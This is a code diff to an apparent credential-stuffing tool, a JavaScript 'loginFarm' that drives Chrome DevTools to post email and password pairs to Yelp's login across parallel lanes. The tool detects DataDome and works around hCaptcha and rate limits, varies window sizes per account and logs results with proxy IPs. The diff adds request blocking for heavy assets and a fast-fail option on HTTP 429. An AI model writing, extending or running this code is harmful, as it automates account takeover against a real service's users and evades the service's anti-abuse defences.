@@ -15,6 +15,25 @@ const { sleep } = require('./http');
 const DEFAULT_SITEKEY = '6660d4df-1884-4ac6-a933-e5f3bd460946';
 // A relay socket that has been silent for this long is a half-open leak.
 const RELAY_IDLE_MS = 75 * 1000;
+// Opt-in (validate only) heavy-asset block list. Never include Yelp core JS/CSS,
+// DataDome or hCaptcha hosts; those must load for the login token to mint.
+const HEAVY_ASSET_PATTERNS = [
+  '*://*.fl.yelpcdn.com/bphoto/*',
+  '*://*.fl.yelpcdn.com/photo/*',
+  '*://*.yelpcdn.com/media/photo/*',
+  '*://*.yelpcdn.com/bphoto/*',
+  '*://*.yelpcdn.com/*.woff*',
+  '*://*.yelpcdn.com/*.ttf',
+  '*://*.yelpcdn.com/*.otf',
+  '*.mp4',
+  '*.webm',
+  '*://*.doubleclick.net/*',
+  '*://*.googlesyndication.com/*',
+  '*://*.google-analytics.com/*',
+  '*://*.googletagmanager.com/*',
+  '*://*.connect.facebook.net/*',
+  '*://*.facebook.com/tr/*',
+];
 const WINDOW_SIZES = [[1366, 768], [1440, 900], [1536, 864], [1600, 900], [1920, 1080]];
 
 // Deterministic desktop size per account: one hardcoded 1000x780 for every
@@ -425,6 +444,9 @@ async function setupTab(B, lane, o) {
   if (o.assets === false) {
     try { await B.sendS(lane, 'Network.setBlockedURLs', { urls: require('./bw-blocklist') }); } catch (e) {}
   }
+  if (o.blockHeavyAssets === true) {
+    try { await B.sendS(lane, 'Network.setBlockedURLs', { urls: HEAVY_ASSET_PATTERNS }); } catch (e) {}
+  }
 }
 
 async function hydrate(B, lane, rounds = 3) {
@@ -536,7 +558,7 @@ async function checkProfileSession(B, o = {}) {
     const a = await withDeadline(B.send('Target.attachToTarget', { targetId: B.first, flatten: true }), Math.min(5000, left()));
     lane.sid = a && a.result && a.result.sessionId;
     if (!lane.sid) return { loggedIn: false, loginRequired: false, reason: 'no_lane', state: snapshot() };
-    await withDeadline(setupTab(B, lane, { tz: o.tz, locale: o.locale, assets: true }), Math.min(10000, left()));
+    await withDeadline(setupTab(B, lane, { tz: o.tz, locale: o.locale, assets: true, blockHeavyAssets: o.blockHeavyAssets === true }), Math.min(10000, left()));
 
     // Navigate once. Page.navigate is bounded: a hung CDP must not block recon.
     await withDeadline(B.sendS(lane, 'Page.navigate', { url: 'https://www.yelp.com/profile' }), Math.min(8000, left()));
@@ -700,7 +722,7 @@ async function loginFarm(o = {}) {
       const a = lane.tid && await B.send('Target.attachToTarget', { targetId: lane.tid, flatten: true });
       lane.sid = a && a.result && a.result.sessionId;
       if (!lane.sid) lane.dark = true;
-      else await setupTab(B, lane, { tz, locale, assets: o.assets !== false });
+      else await setupTab(B, lane, { tz, locale, assets: o.assets !== false, blockHeavyAssets: o.blockHeavyAssets === true });
     }
     // Lane 0 hydrate trước để phát hiện DataDome sớm, các lane còn lại song song.
     const ok0 = await hydrate(B, lanes[0], 3);
@@ -736,7 +758,10 @@ async function loginFarm(o = {}) {
           const r = await parseLogin(B, lane, cred, { csrf: lane.csrf, postPath });
           lane.posted++; posted++;
           row = { email: cred.email, pass: cred.pass, ...r, lane: lane.idx, ip: o.ip || '', at: new Date().toISOString() };
-          if (r.state === 'r429') { lane.pause = Date.now() + 60000; lane.csrf = await csrfOf(B, lane); continue; }
+          if (r.state === 'r429') {
+            if (o.fastFail === true) break;
+            lane.pause = Date.now() + 60000; lane.csrf = await csrfOf(B, lane); continue;
+          }
           if (r.state === 'block') { lane.dark = true; if (!lanes.some(l => !l.dark)) { stop = true; aborted = 'block'; } break; }
           if (r.state === 'tokfail') {
             tokfail++; lane.tokStreak++;
